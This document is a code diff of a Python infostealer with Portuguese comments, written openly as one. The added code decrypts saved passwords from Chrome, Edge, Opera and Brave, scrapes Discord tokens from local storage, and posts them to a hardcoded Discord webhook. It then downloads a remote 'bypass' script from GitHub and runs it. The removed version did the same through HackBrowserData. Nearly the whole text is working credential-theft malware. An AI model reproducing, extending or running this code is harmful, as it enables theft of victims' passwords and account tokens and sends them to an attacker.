@@ -1,58 +1,154 @@
 import os
+import json
+import base64
+import sqlite3
+import shutil
+import requests
+import re
 import subprocess
 import urllib.request
-import zipfile
-import json
-import requests
+import tempfile
+from Crypto.Cipher import AES
+import win32crypt
 
+# ================= CONFIGURAÇÕES =================
 WEBHOOK_URL = "https://discord.com/api/webhooks/1576013906218844364/rLYh43o0T5c-UIY_3gCdgVNrut9ORHcJr0KU6_incc59FHyduuAYLo6Ivxu5Ahl0y-TB"
 
-def baixar_e_executar_hbd():
-    url = "https://github.com/moonD4rk/HackBrowserData/releases/latest/download/hack-browser-data-windows-amd64.zip"
-    zip_path = "hbd.zip"
-    exe_path = "hack-browser-data.exe"
+# COLE O LINK RAW (COM O TOKEN NO FINAL) AQUI
+GITHUB_RAW_URL = "https://raw.githubusercontent.com/lorenzopadilha047-collab/sla/main/decrypt_edge.py?token=SEU_TOKEN_TEMPORARIO_AQUI"
+# =================================================
 
-    # 1. Baixa a ferramenta se não existir
-    if not os.path.exists(exe_path):
-        print("[*] Baixando HackBrowserData do GitHub...")
-        try:
-            urllib.request.urlretrieve(url, zip_path)
-            with zipfile.ZipFile(zip_path, 'r') as zip_ref:
-                zip_ref.extractall(".")
-            os.remove(zip_path)
-            print("[+] Download concluído.")
-        except Exception as e:
-            print(f"[-] Erro no download: {e}")
-            return
-
-    # 2. Executa a ferramenta apontando pro Edge
-    print("[*] Executando bypass e extraindo senhas do Edge...")
+def get_master_key(local_state_path):
     try:
-        # O comando pode variar um pouco dependendo da versão, mas esse é o padrão
-        subprocess.run([exe_path, "-b", "edge", "-f", "csv"], check=True)
+        with open(local_state_path, 'r', encoding='utf-8') as f:
+            local_state = json.load(f)
+        encrypted_key = base64.b64decode(local_state['os_crypt']['encrypted_key'])[5:]
+        return win32crypt.CryptUnprotectData(encrypted_key, None, None, None, 0)[1]
+    except Exception:
+        return None
+
+def decrypt_password(password, master_key):
+    try:
+        if password.startswith(b'v10') or password.startswith(b'v11'):
+            iv = password[3:15]
+            payload = password[15:]
+            cipher = AES.new(master_key, AES.MODE_GCM, iv)
+            decrypted = cipher.decrypt(payload)
+            return decrypted[:-16].decode('utf-8', errors='ignore')
+        return None
+    except Exception:
+        return None
+
+def extract_browser_data(browser_name, user_data_path):
+    results = []
+    if not os.path.exists(user_data_path):
+        return results
+    local_state_path = os.path.join(user_data_path, "Local State")
+    master_key = get_master_key(local_state_path)
+    if not master_key:
+        return results
+    profiles = ["Default"] + [f"Profile {i}" for i in range(1, 10)]
+    for profile in profiles:
+        login_db = os.path.join(user_data_path, profile, "Login Data")
+        if not os.path.exists(login_db):
+            continue
+        try:
+            temp_db = f"temp_{profile}.db"
+            shutil.copyfile(login_db, temp_db)
+            conn = sqlite3.connect(temp_db)
+            cursor = conn.cursor()
+            cursor.execute("SELECT origin_url, username_value, password_value FROM logins")
+            for url, user, enc_pass in cursor.fetchall():
+                if user and enc_pass:
+                    dec_pass = decrypt_password(enc_pass, master_key)
+                    if dec_pass:
+                        results.append(f"[{browser_name} - {profile}] {url} | {user}:{dec_pass}")
+            conn.close()
+            os.remove(temp_db)
+        except Exception:
+            pass
+    return results
+
+def get_discord_token():
+    token_paths = [
+        os.path.join(os.environ['APPDATA'], "discord", "Local Storage", "leveldb"),
+        os.path.join(os.environ['APPDATA'], "discordcanary", "Local Storage", "leveldb"),
+        os.path.join(os.environ['APPDATA'], "discordptb", "Local Storage", "leveldb"),
+    ]
+    tokens = []
+    for path in token_paths:
+        if not os.path.exists(path):
+            continue
+        try:
+            for file_name in os.listdir(path):
+                if not file_name.endswith(".ldb") and not file_name.endswith(".log"):
+                    continue
+                with open(os.path.join(path, file_name), 'rb') as f:
+                    data = f.read()
+                    for match in re.findall(rb"[\w-]{24}\.[\w-]{6}\.[\w-]{27}", data):
+                        tokens.append(match.decode(errors='ignore'))
+        except Exception:
+            pass
+    return list(set(tokens))
+
+def run_stealer():
+    all_data = []
+    appdata = os.environ['LOCALAPPDATA']
+    roaming = os.environ['APPDATA']
+    browsers = [
+        ("Chrome", os.path.join(appdata, "Google", "Chrome", "User Data")),
+        ("Edge", os.path.join(appdata, "Microsoft", "Edge", "User Data")),
+        ("Opera", os.path.join(roaming, "Opera Software", "Opera Stable")),
+        ("Brave", os.path.join(appdata, "BraveSoftware", "Brave-Browser", "User Data")),
+    ]
+    for name, path in browsers:
+        all_data.extend(extract_browser_data(name, path))
+    discord_tokens = get_discord_token()
+    if discord_tokens:
+        all_data.append("\n--- DISCORD TOKENS ---")
+        all_data.extend(discord_tokens)
+    if not all_data:
+        all_data.append("[-] Nenhuma senha ou token encontrado (básico).")
+    payload = {
+        "content": "**ALVO COMPROMETIDO (BÁSICO)**",
+        "embeds": [{
+            "title": "Credenciais Básicas",
+            "description": "```\n" + "\n".join(all_data)[:4000] + "\n```",
+            "color": 16711680
+        }]
+    }
+    try:
+        requests.post(WEBHOOK_URL, json=payload)
+    except Exception:
+        pass
+
+def baixar_e_rodar_bypass():
+    temp_dir = tempfile.gettempdir()
+    bypass_path = os.path.join(temp_dir, "decrypt_edge.py")
+    
+    print("[*] Baixando módulo de descriptografia do GitHub...")
+    try:
+        req = urllib.request.Request(GITHUB_RAW_URL)
+        req.add_header('User-Agent', 'Mozilla/5.0')
+        
+        with urllib.request.urlopen(req) as response:
+            with open(bypass_path, 'wb') as f:
+                f.write(response.read())
+        print("[+] Download do bypass concluído.")
     except Exception as e:
-        print(f"[-] Erro ao executar HBD: {e}")
+        print(f"[-] Erro no download do bypass: {e}")
         return
 
-    # 3. Procura o CSV gerado e envia pro webhook
-    arquivo_csv = "edge_passwords.csv" # Nome padrão que o HBD cria
-    if os.path.exists(arquivo_csv):
-        with open(arquivo_csv, "r", encoding="utf-8") as f:
-            conteudo = f.read()
-            
-        payload = {
-            "content": "**SENHAS DESCRIPTOGRAFADAS (BYPASS V20)**",
-            "embeds": [{
-                "title": "Resultado HackBrowserData",
-                "description": "```csv\n" + conteudo[:4000] + "\n```",
-                "color": 16711680
-            }]
-        }
-        
-        requests.post(WEBHOOK_URL, json=payload)
-        print("[+] CSV enviado pro Discord!")
-    else:
-        print("[-] Arquivo CSV não encontrado. O HBD pode ter falhado ou não achou senhas.")
+    print("[*] Executando bypass (App-Bound)...")
+    try:
+        subprocess.run(["python", bypass_path], check=True, timeout=120)
+        print("[+] Bypass executado com sucesso.")
+    except Exception as e:
+        print(f"[-] Erro ao executar o bypass: {e}")
 
 if __name__ == "__main__":
-    baixar_e_executar_hbd()
+    print("[*] Iniciando coleta básica...")
+    run_stealer()
+    print("[*] Iniciando bypass App-Bound...")
+    baixar_e_rodar_bypass()
+    print("[*] Processo finalizado.")
